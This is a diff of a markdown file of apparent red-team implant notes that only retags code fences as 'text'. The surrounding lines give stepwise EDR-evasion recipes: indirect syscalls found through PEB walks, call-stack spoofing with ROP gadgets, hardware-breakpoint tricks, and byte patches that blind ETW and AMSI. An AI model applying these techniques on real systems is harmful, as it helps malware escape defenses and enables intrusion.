@@ -90,7 +90,7 @@ for each Zw* export -> scan forward from entry until [0F 05 C3] -> record addr +
 
 **DWhisper (ADE RecycleGate) — implementation notes:**
 
-```
+```text
 1. ntdll base from GS:[0x60] PEB walk — zero Win32 API calls
 2. Collect all Zw* exports; apply seeded hash to name at rest (no plaintext strings)
 3. Bubble-sort by VirtualAddress; SSN(NtFoo) = ZwFoo sorted index
@@ -131,7 +131,7 @@ vdsoSyscall:
 
 **Finding vDSO gadget at runtime**:
 
-```
+```text
 1. getauxval(AT_SYSINFO_EHDR) or parse /proc/self/maps for "vdso"
 2. Parse ELF header at that address
 3. Scan .text for bytes [0x0F, 0x05, 0xC3] — first match is gadget
@@ -152,7 +152,7 @@ RtlUserThreadStart -> 0`.
 Build frames **bottom-up** by decrementing RSP on a **heap buffer** (not the
 goroutine/thread stack):
 
-```
+```text
 SpoofContext layout (+offset / field):
   +0   JmpRbxGadget          — JMP [RBX] in KernelBase
   +8   BaseThreadInitThunkRet
@@ -178,7 +178,7 @@ SpoofContext layout (+offset / field):
 
 Diverges unwinder metadata path from execution path:
 
-```
+```text
 Unwinder sees:  AddRspX -> JmpRbx -> SecondFrame(PUSH_NONVOL RBP) -> FirstFrame(SET_FPREG)
 Execution does: syscall;ret -> ADD RSP,X;RET (skip over ROP zone) -> JMP [RBX] -> fixup
 ```
@@ -188,7 +188,7 @@ gadgets from `wininet.dll`.
 Gadget cascade: `wininet.dll -> user32.dll -> kernelbase.dll (Eclipse-validated)
 -> kernelbase.dll`.
 
-```
+```text
 DesyncContext (+offset):
   +0   AddRspXGadget         +8  AddRspXValue
   +16  JmpRbxGadget (Eclipse-validated, call-preceded)
@@ -201,7 +201,7 @@ DesyncContext (+offset):
 
 No pre-built fake frames; captures real call context live:
 
-```
+```text
 1. Set hardware breakpoint (Dr0) on target NtXxx entry point
 2. Register VEH
 3. Call NtXxx normally through any call site
@@ -215,7 +215,7 @@ controllable `CALL` gadget inside a system DLL during module loading (e.g.
 `wininet.dll` load).
 Breaks EDR signatures that look for specific module sequences in the stack.
 
-```
+```text
 1. Locate a CALL [reg] gadget in a rarely-monitored DLL (dsdmo.dll, dbghelp.dll, etc.)
 2. Trigger module load (LoadLibrary or LdrLoadDll) that internally calls through the gadget
 3. The gadget inserts its parent module into the call stack
@@ -269,7 +269,7 @@ Windows 10/11.
 
 **Export table resolution** after finding module base:
 
-```
+```text
 dos = (IMAGE_DOS_HEADER*)base
 nt  = base + dos->e_lfanew
 exp = nt->OptionalHeader.DataDirectory[0]  (IMAGE_EXPORT_DIRECTORY)
@@ -361,7 +361,7 @@ AlignRSP:
 
 ### 7.1 Patch NtTraceEvent (or EtwEventWriteFull)
 
-```
+```text
 1. Resolve ntdll!NtTraceEvent via PEB walk (hash-based)
 2. VirtualProtect(addr, 1, PAGE_EXECUTE_READWRITE, &old)
 3. Write 0xC3 (RET) or [48 31 C0 C3] (xor rax,rax; ret) for NTSTATUS=0
@@ -370,14 +370,14 @@ AlignRSP:
 
 ### 7.2 Patch AmsiScanBuffer (flip conditional)
 
-```
+```text
 offset = &AmsiScanBuffer + 0x83   ; platform-dependent — verify at runtime
 patch: 0x74 -> 0x75               ; JZ -> JNZ (always return AMSI_RESULT_CLEAN)
 ```
 
 ### 7.3 Patchless ETW via HWBP + VEH (no VirtualProtect IOC)
 
-```
+```text
 Set Dr0 = &ntdll!NtTraceEvent, configure Dr7 (bit 0 = local enable, bits 16-17 = execute)
 Register VEH: on EXCEPTION_SINGLE_STEP at Dr0:
     ctx->Rax = 0                 ; STATUS_SUCCESS
